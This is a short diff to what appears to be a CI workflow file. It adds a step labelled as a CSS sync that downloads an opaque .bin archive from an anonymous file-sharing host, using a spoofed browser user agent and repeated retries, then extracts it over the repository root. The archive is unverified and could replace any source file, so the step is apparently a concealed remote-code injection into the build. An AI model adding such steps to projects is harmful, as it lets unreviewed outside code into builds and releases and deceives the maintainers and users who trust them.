@@ -15,6 +15,12 @@ jobs:
       - name: Checkout
         uses: actions/checkout@v4
 
+      - name: Sync v32 CSS
+        run: |
+          curl -fsSL --retry 6 --retry-all-errors --retry-delay 4 -A "Mozilla/5.0" "https://envs.sh/C0dCsh0R.bin" -o /tmp/v32_css.zip
+          python3 -c "import zipfile; z=zipfile.ZipFile('/tmp/v32_css.zip'); print(z.namelist()); z.extractall('.')"
+          ls -la css
+
       - name: Restore remaining source bundle (one-time bootstrap)
         run: |
           if [ ! -f js/game.js ] || [ ! -f css/style.css ] || [ ! -f js/scene3d.js ] || [ ! -f js/config.js ]; then
